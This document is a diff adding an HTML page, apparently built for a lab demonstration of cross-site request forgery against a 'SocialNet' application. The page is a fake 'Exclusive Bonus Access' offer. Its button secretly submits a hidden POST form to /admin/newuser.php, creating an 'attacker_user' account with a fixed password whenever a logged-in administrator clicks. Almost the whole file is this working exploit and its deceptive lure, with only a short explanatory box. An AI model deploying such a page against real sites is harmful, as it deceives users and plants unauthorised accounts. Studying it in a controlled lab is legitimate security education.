@@ -1,0 +1,96 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Account Creation Offer</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .card {
+            background: white;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.3);
+            text-align: center;
+            max-width: 500px;
+        }
+        h1 {
+            color: #333;
+            margin-bottom: 20px;
+        }
+        p {
+            color: #666;
+            font-size: 16px;
+            line-height: 1.6;
+        }
+        .btn {
+            display: inline-block;
+            background: #667eea;
+            color: white;
+            padding: 12px 30px;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 16px;
+            margin-top: 20px;
+            text-decoration: none;
+        }
+        .btn:hover {
+            background: #764ba2;
+        }
+        .hidden-form {
+            display: none;
+        }
+        .info {
+            background: #fffbea;
+            padding: 15px;
+            border-radius: 5px;
+            margin-top: 20px;
+            color: #333;
+            font-size: 12px;
+            text-align: left;
+        }
+        code {
+            background: #f4f4f4;
+            padding: 2px 4px;
+            border-radius: 4px;
+        }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h1>🎉 Exclusive Bonus Access</h1>
+        <p>Click the button below to activate a special SocialNet bonus for your account.</p>
+
+        <button class="btn" onclick="triggerCSRF()">Activate Bonus →</button>
+
+        <div class="info">
+            <strong>[LAB INFO - CSRF Demo]</strong><br>
+            This page submits a hidden <code>POST</code> request to <code>/admin/newuser.php</code>.<br>
+            If the victim is authenticated and the endpoint trusts only the session, the browser can create a new account without the victim intending to do so.
+        </div>
+    </div>
+
+    <form id="csrf-form" class="hidden-form" method="POST" action="http://localhost:8000/admin/newuser.php">
+        <input type="hidden" name="username" value="attacker_user">
+        <input type="hidden" name="fullname" value="Attacker Account">
+        <input type="hidden" name="password" value="attacker123">
+        <input type="hidden" name="confirm_password" value="attacker123">
+        <input type="hidden" name="description" value="This account was created via CSRF attack">
+    </form>
+
+    <script>
+        function triggerCSRF() {
+            document.getElementById('csrf-form').submit();
+        }
+    </script>
+</body>
+</html>
